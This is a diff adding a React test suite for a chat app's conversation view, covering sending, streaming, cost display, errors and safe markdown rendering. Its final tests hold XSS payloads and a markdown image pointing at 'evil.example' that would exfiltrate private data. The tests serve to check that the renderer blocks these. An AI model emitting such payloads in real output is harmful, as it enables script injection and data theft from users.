@@ -1,0 +1,388 @@
+import { act, cleanup, fireEvent, render, screen, waitFor } from "@testing-library/react";
+import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
+import type { AliasInfo, Message, ReplyEvent, Session } from "@warpcore/contracts";
+import { Conversation } from "./conversation";
+import { ConversationProvider, useConversation } from "./conversation-state";
+import { StreamingText } from "./streaming-text";
+
+const SESSION_ID = "11111111-1111-4111-8111-111111111111";
+const REPLY_ID = "22222222-2222-4222-8222-222222222222";
+const NOW = new Date(0).toISOString();
+
+const session = (over: Partial<Session> = {}): Session => ({
+  id: SESSION_ID,
+  title: "Earlier",
+  projectTag: null,
+  partition: "personal",
+  lastSeq: 0,
+  createdAt: NOW,
+  updatedAt: NOW,
+  ...over,
+});
+
+let nextSeq = 1;
+const message = (over: Partial<Message>): Message => {
+  const seq = nextSeq++;
+  return {
+    id: `33333333-3333-4333-8333-${String(seq).padStart(12, "0")}`,
+    sessionId: SESSION_ID,
+    seq,
+    role: "assistant",
+    content: "",
+    status: "complete",
+    toolCalls: null,
+    toolCallId: null,
+    alias: null,
+    model: null,
+    routing: null,
+    inputTokens: null,
+    outputTokens: null,
+    costUsd: null,
+    createdAt: NOW,
+    ...over,
+  };
+};
+
+const ALIASES: AliasInfo[] = [
+  { alias: "draft", description: "Everyday questions", model: "ollama_chat/qwen3.6:35b", fallback: "anthropic/claude-haiku-5-5" },
+  { alias: "frontier", description: "The strongest model", model: "anthropic/claude-opus-5-5", fallback: "anthropic/claude-opus-5-5" },
+];
+
+const reply = { id: REPLY_ID, sessionId: SESSION_ID, alias: "draft", state: "running" };
+
+class FakeSource {
+  static opened: FakeSource[] = [];
+  readyState = 1;
+  onmessage: EventSource["onmessage"] = null;
+  onerror: EventSource["onerror"] = null;
+  constructor(readonly url: string) {
+    FakeSource.opened.push(this);
+  }
+  close() {
+    this.readyState = 2;
+  }
+  id = 0;
+  emit(event: ReplyEvent) {
+    this.id += 1;
+    act(() => {
+      this.onmessage?.call(this as never, new MessageEvent("message", { data: JSON.stringify(event), lastEventId: String(this.id) }));
+    });
+  }
+}
+
+type Route = { status?: number; body: unknown };
+/** The API, answered by path. The handler can change an answer as a test goes on. */
+function fakeApi(overrides: Record<string, Route | (() => Route)> = {}) {
+  const calls: { method: string; path: string; body: unknown }[] = [];
+  const routes: Record<string, Route | (() => Route)> = {
+    "GET /api/sessions": { body: { sessions: [] } },
+    "GET /api/aliases": { body: { aliases: ALIASES } },
+    "GET /api/spend": { body: { spend: { todayUsd: 1, capUsd: 10, warning: false } } },
+    "POST /api/sessions": { body: { session: session({ title: "hello" }) } },
+    [`GET /api/sessions/${SESSION_ID}`]: { body: { session: session() } },
+    [`GET /api/sessions/${SESSION_ID}/messages`]: { body: { messages: [] } },
+    [`POST /api/sessions/${SESSION_ID}/messages`]: () => ({ body: { message: message({ role: "user", content: "hello", alias: "draft" }) } }),
+    [`GET /api/sessions/${SESSION_ID}/replies/active`]: { body: { reply: null } },
+    [`POST /api/sessions/${SESSION_ID}/replies`]: { body: { reply } },
+    [`POST /api/sessions/${SESSION_ID}/replies/${REPLY_ID}/cancel`]: { body: { reply } },
+    ...overrides,
+  };
+  vi.stubGlobal(
+    "fetch",
+    vi.fn(async (url: string, init?: RequestInit) => {
+      const path = url.split("?")[0]!;
+      const method = init?.method ?? "GET";
+      calls.push({ method, path, body: init?.body ? JSON.parse(init.body as string) : undefined });
+      const route = routes[`${method} ${path}`];
+      const { status = 200, body } = typeof route === "function" ? route() : (route ?? { status: 404, body: { error: { message: "No such route." } } });
+      return new Response(JSON.stringify(body), { status });
+    }),
+  );
+  return { calls, routes };
+}
+
+const show = () =>
+  render(
+    <ConversationProvider>
+      <Conversation />
+    </ConversationProvider>,
+  );
+
+const type = (text: string) => fireEvent.change(screen.getByRole("textbox", { name: "Message" }), { target: { value: text } });
+const source = () => FakeSource.opened.at(-1)!;
+
+async function startReplying() {
+  show();
+  await screen.findByRole("button", { name: /Alias: draft/ });
+  type("hello");
+  fireEvent.click(screen.getByRole("button", { name: "Send" }));
+  await waitFor(() => expect(FakeSource.opened).toHaveLength(1));
+}
+
+const ROUTING: ReplyEvent = { type: "routing", alias: "draft", model: "ollama_chat/qwen3.6:35b", routing: "primary" };
+
+beforeEach(() => {
+  FakeSource.opened = [];
+  nextSeq = 1;
+  localStorage.clear();
+  vi.stubGlobal("EventSource", FakeSource);
+});
+
+afterEach(() => {
+  cleanup();
+  vi.unstubAllGlobals();
+});
+
+describe("sending", () => {
+  it("creates a session titled from the message, then follows the reply", async () => {
+    const { calls } = fakeApi();
+    await startReplying();
+    expect(calls.find((c) => c.method === "POST" && c.path === "/api/sessions")?.body).toEqual({ title: "hello" });
+    expect(calls.find((c) => c.path.endsWith("/messages") && c.method === "POST")?.body).toEqual({ content: "hello", alias: "draft" });
+    expect(calls.find((c) => c.path.endsWith("/replies"))?.body).toEqual({ alias: "draft" });
+    expect(source().url).toBe(`/api/sessions/${SESSION_ID}/replies/${REPLY_ID}/events?after=0`);
+    expect(screen.getByRole("textbox", { name: "Message" })).toHaveValue("");
+    expect(screen.getByText("hello")).toBeVisible();
+  });
+
+  it("shows text as it arrives, then the stored message with its provenance", async () => {
+    fakeApi();
+    await startReplying();
+    expect(screen.getByText("Waiting for draft")).toBeVisible();
+    source().emit(ROUTING);
+    expect(screen.getByText("Thinking")).toBeVisible();
+    source().emit({ type: "token", text: "Hi " });
+    source().emit({ type: "token", text: "**there**" });
+    await waitFor(() => expect(screen.getByText("there").tagName).toBe("STRONG"));
+    expect(screen.queryByText("Thinking")).toBeNull();
+    expect(screen.getByRole("button", { name: "Stop" })).toBeVisible();
+
+    source().emit({ type: "done", message: message({ content: "Hi **there**", alias: "draft", model: ROUTING.model, routing: "primary", costUsd: "0.000000" }) });
+    await waitFor(() => expect(screen.queryByRole("button", { name: "Stop" })).toBeNull());
+    expect(screen.getByRole("button", { name: /Answered by draft/ })).toBeVisible();
+    expect(screen.queryByText("Fallback")).toBeNull();
+    expect(source().readyState).toBe(2);
+  });
+
+  it("sends with Enter, and leaves Shift+Enter for a new line", async () => {
+    const { calls } = fakeApi();
+    show();
+    await screen.findByRole("button", { name: /Alias: draft/ });
+    type("hello");
+    const box = screen.getByRole("textbox", { name: "Message" });
+    fireEvent.keyDown(box, { key: "Enter", shiftKey: true });
+    expect(calls.some((c) => c.method === "POST")).toBe(false);
+    fireEvent.keyDown(box, { key: "Enter" });
+    await waitFor(() => expect(calls.some((c) => c.method === "POST")).toBe(true));
+  });
+
+  it("does nothing with an empty message", async () => {
+    const { calls } = fakeApi();
+    show();
+    await screen.findByRole("button", { name: /Alias: draft/ });
+    type("   ");
+    expect(screen.getByRole("button", { name: "Send" })).toBeDisabled();
+    fireEvent.keyDown(screen.getByRole("textbox", { name: "Message" }), { key: "Enter" });
+    await act(async () => {});
+    expect(calls.some((c) => c.method === "POST")).toBe(false);
+  });
+
+  it("puts the words back when the message never reached the server", async () => {
+    fakeApi({ "POST /api/sessions": { status: 500, body: { error: { message: "Something went wrong on the server." } } } });
+    show();
+    await screen.findByRole("button", { name: /Alias: draft/ });
+    type("keep me");
+    fireEvent.click(screen.getByRole("button", { name: "Send" }));
+    await screen.findByRole("alert");
+    expect(screen.getByRole("alert")).toHaveTextContent("Something went wrong on the server.");
+    expect(screen.getByRole("textbox", { name: "Message" })).toHaveValue("keep me");
+  });
+});
+
+describe("provenance", () => {
+  it("marks a fallback quietly", async () => {
+    fakeApi({
+      "GET /api/sessions": { body: { sessions: [session()] } },
+      [`GET /api/sessions/${SESSION_ID}/messages`]: {
+        body: { messages: [message({ role: "user", content: "q" }), message({ content: "a", alias: "code-deep", model: "anthropic/claude-sonnet-5-5", routing: "fallback", inputTokens: 3, outputTokens: 4, costUsd: "0.012300" })] },
+      },
+    });
+    show();
+    const trigger = await screen.findByRole("button", { name: /Answered by code-deep/ });
+    expect(screen.getByText("Fallback")).toBeVisible();
+    fireEvent.click(trigger);
+    expect(await screen.findByText("claude-sonnet-5-5")).toBeVisible();
+    expect(screen.getByText("3 in, 4 out")).toBeVisible();
+    // In the details, and as the session's total in the header.
+    expect(screen.getAllByText("$0.01")).toHaveLength(2);
+  });
+
+  it("shows the session's cost, and today's spend only near the cap", async () => {
+    const messages = [message({ role: "user", content: "q" }), message({ content: "a", alias: "frontier", costUsd: "0.005000" })];
+    fakeApi({
+      "GET /api/sessions": { body: { sessions: [session()] } },
+      [`GET /api/sessions/${SESSION_ID}/messages`]: { body: { messages } },
+    });
+    show();
+    expect(await screen.findByText("$0.0050")).toBeVisible();
+    cleanup();
+    fakeApi({
+      "GET /api/sessions": { body: { sessions: [session()] } },
+      [`GET /api/sessions/${SESSION_ID}/messages`]: { body: { messages } },
+      "GET /api/spend": { body: { spend: { todayUsd: 8.5, capUsd: 10, warning: true } } },
+    });
+    show();
+    expect(await screen.findByText("$8.50 of $10.00 today")).toBeVisible();
+  });
+
+  it("offers aliases with their models, and remembers the choice", async () => {
+    fakeApi();
+    show();
+    fireEvent.click(await screen.findByRole("button", { name: /Alias: draft/ }));
+    expect(await screen.findByText("qwen3.6:35b, or claude-haiku-5-5 when that can't answer")).toBeVisible();
+    fireEvent.click(screen.getByText("The strongest model"));
+    await screen.findByRole("button", { name: /Alias: frontier/ });
+    expect(localStorage.getItem("warpcore.alias")).toBe("frontier");
+    cleanup();
+    fakeApi();
+    show();
+    await screen.findByRole("button", { name: /Alias: frontier/ });
+  });
+
+  it("forgets a remembered alias that no longer exists", async () => {
+    localStorage.setItem("warpcore.alias", "retired");
+    fakeApi();
+    show();
+    await screen.findByRole("button", { name: /Alias: draft/ });
+  });
+});
+
+describe("when things go wrong", () => {
+  it("keeps what came, says why, and offers Try again", async () => {
+    const { calls } = fakeApi();
+    await startReplying();
+    source().emit(ROUTING);
+    source().emit({
+      type: "error",
+      code: "gateway_error",
+      message: "The model stopped responding.",
+      partial: message({ content: "half a thou", status: "interrupted", alias: "draft" }),
+    });
+    expect(await screen.findByRole("alert")).toHaveTextContent("The model stopped responding.");
+    expect(screen.getByText("half a thou")).toBeVisible();
+    expect(screen.getByText("Cut off")).toBeVisible();
+
+    fireEvent.click(screen.getByRole("button", { name: "Try again" }));
+    await waitFor(() => expect(FakeSource.opened).toHaveLength(2));
+    expect(calls.filter((c) => c.path.endsWith("/replies") && c.method === "POST")).toHaveLength(2);
+    await waitFor(() => expect(screen.queryByRole("alert")).toBeNull());
+  });
+
+  it("stops a reply on request", async () => {
+    const { calls } = fakeApi();
+    await startReplying();
+    fireEvent.click(screen.getByRole("button", { name: "Stop" }));
+    await waitFor(() => expect(calls.some((c) => c.path.endsWith("/cancel"))).toBe(true));
+    source().emit({ type: "done", message: message({ content: "some", status: "cancelled", alias: "draft" }) });
+    expect(await screen.findByText("Stopped")).toBeVisible();
+  });
+
+  it("says so when signed out, or when nothing can load", async () => {
+    fakeApi({ "GET /api/sessions": { status: 401, body: { error: { message: "Sign in." } } } });
+    show();
+    expect(await screen.findByText(/Sign in through Cloudflare Access/)).toBeVisible();
+    cleanup();
+    fakeApi({ "GET /api/sessions": { status: 500, body: {} } });
+    show();
+    expect(await screen.findByText(/couldn't be loaded/)).toBeVisible();
+  });
+
+  it("explains an empty picker when no gateway is connected", async () => {
+    fakeApi({ "GET /api/aliases": { body: { aliases: [] } } });
+    show();
+    expect(await screen.findByText("No models are connected yet.")).toBeVisible();
+    expect(screen.getByRole("button", { name: "No aliases available" })).toBeDisabled();
+  });
+});
+
+describe("another device", () => {
+  it("picks up a reply already running in the newest session", async () => {
+    fakeApi({
+      "GET /api/sessions": { body: { sessions: [session()] } },
+      [`GET /api/sessions/${SESSION_ID}/replies/active`]: { body: { reply } },
+    });
+    show();
+    await waitFor(() => expect(FakeSource.opened).toHaveLength(1));
+    source().emit({ type: "token", text: "already going" });
+    expect(await screen.findByText("already going")).toBeVisible();
+  });
+
+  it("catches up on coming back to the page", async () => {
+    const api = fakeApi({ "GET /api/sessions": { body: { sessions: [session()] } } });
+    show();
+    await screen.findByRole("button", { name: /Alias: draft/ });
+    api.routes[`GET /api/sessions/${SESSION_ID}/messages`] = { body: { messages: [message({ role: "user", content: "from the phone" })] } };
+    vi.spyOn(document, "visibilityState", "get").mockReturnValue("visible");
+    act(() => {
+      document.dispatchEvent(new Event("visibilitychange"));
+    });
+    expect(await screen.findByText("from the phone")).toBeVisible();
+    vi.restoreAllMocks();
+  });
+});
+
+describe("the conversation slot", () => {
+  it("survives being unmounted, as a phone switching tabs does", async () => {
+    fakeApi();
+    function Slots({ showing }: { showing: boolean }) {
+      return <ConversationProvider>{showing ? <Conversation /> : <Peek />}</ConversationProvider>;
+    }
+    function Peek() {
+      return <p>{useConversation().live?.text ?? "nothing"}</p>;
+    }
+    const { rerender } = render(<Slots showing />);
+    await screen.findByRole("button", { name: /Alias: draft/ });
+    type("hello");
+    fireEvent.click(screen.getByRole("button", { name: "Send" }));
+    await waitFor(() => expect(FakeSource.opened).toHaveLength(1));
+
+    rerender(<Slots showing={false} />);
+    source().emit({ type: "token", text: "still going" });
+    expect(await screen.findByText("still going")).toBeVisible();
+    expect(source().readyState).toBe(1);
+
+    rerender(<Slots showing />);
+    expect(await screen.findByText("still going")).toBeVisible();
+  });
+});
+
+describe("StreamingText", () => {
+  it("formats markdown", () => {
+    render(<StreamingText text={"# Title\n\n- one\n\n`code`\n\n| a |\n|---|\n| b |"} />);
+    expect(screen.getByRole("heading", { name: "Title" })).toBeVisible();
+    expect(screen.getByRole("listitem")).toHaveTextContent("one");
+    expect(screen.getByText("code").tagName).toBe("CODE");
+    expect(screen.getByRole("table")).toBeVisible();
+  });
+
+  it("never runs what a model writes", () => {
+    const { container } = render(<StreamingText text={'<script>alert(1)</script><img src=x onerror=alert(1)>\n\n[click](javascript:alert(1))'} />);
+    expect(container.querySelector("script")).toBeNull();
+    expect(container.querySelector("img")).toBeNull();
+    const link = screen.getByText("click");
+    expect(link.getAttribute("href") ?? "").not.toContain("javascript");
+  });
+
+  it("doesn't fetch a model's images, which could carry the conversation away", () => {
+    const { container } = render(<StreamingText text={"![secret](https://evil.example/?q=private)"} />);
+    expect(container.querySelector("img")).toBeNull();
+    expect(screen.getByRole("link", { name: "secret" })).toHaveAttribute("rel", "noopener noreferrer");
+  });
+
+  it("opens links apart from the app", () => {
+    render(<StreamingText text={"[docs](https://example.com)"} />);
+    const link = screen.getByRole("link", { name: "docs" });
+    expect(link).toHaveAttribute("target", "_blank");
+    expect(link).toHaveAttribute("rel", "noopener noreferrer");
+  });
+});
